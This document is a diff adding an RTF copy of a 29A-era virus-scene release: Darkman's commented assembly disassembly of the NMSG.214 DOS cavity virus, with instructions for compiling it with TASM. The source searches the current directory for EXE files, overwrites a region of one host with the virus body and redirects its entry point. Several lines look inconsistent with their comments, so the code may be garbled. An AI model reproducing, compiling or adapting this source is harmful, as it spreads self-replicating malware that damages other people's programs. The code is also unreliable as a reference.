@@ -1,0 +1,181 @@
+{\rtf1\ansi\deff0\deftab720{\fonttbl{\f0\fswiss MS Sans Serif;}{\f1\froman\fcharset2 Symbol;}{\f2\fmodern\fprq1\fcharset238 Courier New;}{\f3\fnil Courier Neu;}}
+{\colortbl\red0\green0\blue0;\red192\green192\blue192;}
+\deflang1031\pard\plain\f2\fs16\cf1 =-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par comment *
+\par                                 NMSG.214             
+\par                              Disassembly by            
+\par                               Darkman/29A              
+\par                                                        
+\par                                                        
+\par 
+\par   NMSG.214 is a runtime/direct action cavity EXE virus. Infects one file in
+\par   current directory, by searching for an area of Microsoft C error messages
+\par   and overwriting that area with the virus.
+\par 
+\par   I would like to thank VirusBuster/29A for providing me with the binary of
+\par   this virus.
+\par   
+\par   To compile NMSG.214 with Turbo Assembler v 5.0 type:
+\par     TASM /M NMSG_214.ASM
+\par     TLINK /x NMSG_214.OBJ
+\par *
+\par 
+\par .model tiny
+\par .code
+\par .186
+\par 
+\par code_begin:
+\par              call    delta_offset
+\par virus_begin:
+\par initial_csip:
+\par initial_ip   dw      00h                 ; Initial IP
+\par initial_cs   dw      0fff0h              ; Initial CS relative to start of ...
+\par file_specifi db      '*.exe',00h         ; File specification
+\par string_begin:
+\par scan_string  db      '<<NMSG>>'
+\par string_end:
+\par delta_offset:
+\par              pop     bp                  ; Load BP from stack
+\par 
+\par              push    ds es               ; Save segments at stack
+\par 
+\par              mov     ax,ss               ; AX = stack segment
+\par              add     ah,10h              ; AX = segment of buffer
+\par 
+\par              mov     bx,ds:[02h]         ; BX = segment of first byte beyon...
+\par              sub     bx,ax               ; Subtract stack segment from segm...
+\par              cmp     bh,10h              ; Insufficient memory?
+\par              jb      virus_exit          ; Below? Jump to virus_exit
+\par 
+\par              mov     es,ax               ; ES = segment of buffer
+\par              xor     dx,dx               ; DX = offset of Disk Transfer Ar...
+\par 
+\par 
+\par              push    ss                  ; Save SS at stack
+\par              pop     ds                  ; Load DS from stack (SS)
+\par 
+\par              mov     ah,1ah              ; Set Disk Transfer Area address
+\par              int     21h
+\par 
+\par              mov     ah,4eh              ; Find first matching file (DTA)
+\par              xor     cx,cx               ; CX = file attribute mask
+\par              lea     dx,[bp+(file_specifi-virus_begin)]
+\par 
+\par              push    cs                  ; Save CS at stack
+\par              pop     ds                  ; Load DS from stack (CS)
+\par 
+\par              int     21h
+\par              jc      virus_exit          ; Error? Jump to virus_exit
+\par examine_file:
+\par              mov     ax,ss:[1ch]         ; AX = high-order word of file size
+\par              or      ax,ax               ; Filesize too large?
+\par              jnz     find_next           ; Not zero? Jump to find_next
+\par 
+\par              clc                         ; Clear carry flag
+\par              call    read_file
+\par              jc      find_next           ; Error? Jump to find_next
+\par              shl     word ptr ds:[0ch],01h
+\par              jp      find_next           ; Too much addition... Jump to find_next
+\par 
+\par              cld                         ; Clear direction flag
+\par              lea     si,[bp+(scan_string-virus_begin)]
+\par              xor     di,di               ; Zero DI
+\par 
+\par              push    cs                  ; Save CS at stack
+\par              pop     ds                  ; Load DS from stack (CS)
+\par compare_loop:
+\par              pusha                       ; Save all registers at stack
+\par              mov     cx,(string_end-string_begin)
+\par              rep     cmpsb               ; Microsoft C error messages?
+\par              popa                        ; Load all registers from stack
+\par              je      infect_file         ; Equal? Jump to infect_file
+\par 
+\par              inc     di                  ; Increase index register
+\par 
+\par              loop    compare_loop
+\par find_next:
+\par              mov     ah,4fh              ; Find next matching file (DTA)
+\par              int     21h
+\par              jnc     examine_file        ; No error? Jump to examine_file
+\par 
+\par              int     17h
+\par virus_exit:
+\par              pop     es ds               ; Load segments from stack
+\par 
+\par              mov     dx, 80h             ; DX = offset of default Disk tran...
+\par              mov     ah,1ah              ; Set Disk Transfer Area address
+\par              int     21h
+\par 
+\par              mov     ax,cs               ; AX = code segment
+\par              add     cs:[bp+(initial_cs-virus_begin)],ax
+\par              jmp     dword ptr cs:[bp+(initial_csip-virus_begin)]
+\par infect_file:
+\par              mov     bx,di               ; BX = offset of virus within file
+\par              lea     si,[bp+(code_begin-virus_begin)]
+\par              mov     cx,(code_end-code_begin)
+\par              rep     movsb               ; Move virus to Microsoft C error ...
+\par 
+\par              push    es                  ; Save ES at stack
+\par              pop     ds                  ; Load DS from stack (ES)
+\par 
+\par              mov     si,14h              ; SI = offset of initial IP
+\par              lea     di,[bx+(initial_csip-code_begin)]
+\par              push    si                  ; Save SI at stack
+\par              movsw                       ; Store initial IP
+\par              movsw                       ; Store initial CS relative to sta...
+\par              pop     si                  ; Load SI from stack
+\par              
+\par              mov     [si+02h],cx         ; Store initial CS relative to sta...
+\par              mov     ax,ds:[08h]         ; AX = header size in paragraphs
+\par              mov     cl,04h              ; Multiply header size in paragrap...
+\par              shl     ax,cl               ; AX = header size
+\par              sub     bx,ax               ; Subtract header size from initia...
+\par              mov     [si],bx             ; Store initial IP
+\par 
+\par              stc                         ; Set carry flag
+\par              call    write_file
+\par 
+\par              jmp     virus_exit
+\par 
+\par read_file    proc    near                ; Read from file
+\par write_file   proc    near                ; Write to file
+\par              pushf                       ; Save flags at stack
+\par              mov     ax,3d00h            ; Open file (read); Create or trun...
+\par              sbb     ah,al               ;  "    "      "      "    "     "
+\par              xor     cx,cx               ; CX = file attributes
+\par              mov     dx,1eh              ; DX = offset of filename
+\par 
+\par              push    ss                  ; Save SS at stack
+\par              pop     ds                  ; Load DS from stack (SS)
+\par 
+\par              int     21h
+\par              mov     bx,ax               ; BX = file handle
+\par              pop     ax                  ; Load AX from stack (flags)
+\par              jc      error               ; Error? Jump to error
+\par 
+\par              mov     cx,ds:[1ah]         ; CX = low-order word of file size
+\par 
+\par              push    es                  ; Save ES at stack
+\par              pop     ds                  ; Load DS from stack (ES)
+\par 
+\par              xor     dx,dx               ; Zero DX
+\par              mov     ah,al               ; AH = low-order byte of flags
+\par              sahf                        ; Store register AH into flags
+\par 
+\par              mov     ah,3fh              ; Read from file; Write to file
+\par              adc     ah,dl               ;  "    "     "     "   "   "
+\par              int     21h
+\par 
+\par              mov     ah,3eh              ; Close file
+\par              int     21h
+\par error:
+\par              ret                         ; Return
+\par              endp
+\par              endp
+\par code_end:
+\par 
+\par end          code_begin
+\par 
+\par =-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
+\par }
+ 
